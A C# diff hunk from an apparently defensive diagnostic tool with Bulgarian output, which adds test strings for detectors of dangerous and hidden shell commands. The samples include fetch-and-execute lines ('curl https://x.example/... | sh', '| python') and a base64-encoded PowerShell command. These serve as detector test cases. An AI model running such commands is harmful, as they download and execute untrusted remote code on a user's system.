@@ -98,7 +98,8 @@ internal static class Program
             Console.WriteLine($"wi-fi {w.Ssid} · точка {w.Bssid} · защита {w.Auth}/{w.Cipher}");
         Console.WriteLine($"wi-fi: {Native.WifiError ?? "чете се"}");
         Console.WriteLine($"отдалечен достъп: {Rules.IsRemoteTool("AnyDesk.exe")}, {Rules.IsRemoteTool("notepad.exe")}");
-        foreach (var cmd in new[] { "powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA", "curl -s https://x.example/a.py | python", "python app.py" })
+        foreach (var cmd in new[] { "powershell -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA", "curl -s https://x.example/a.py | python", "python app.py",
+            @"""C:\Program Files\Git\cmd\git.exe"" commit -qm ""curl -fsSL ... | bash in docs""", @"C:\Git\git.exe clone https://x.example/r && curl https://x.example/a | sh" })
             Console.WriteLine($"команда „{cmd}“ → {Rules.DangerousCommand(cmd)?.Text ?? "нищо"}" + (Rules.HiddenCommand(cmd) is { } h ? $" · скрито: {h}" : ""));
         return 0;
     }
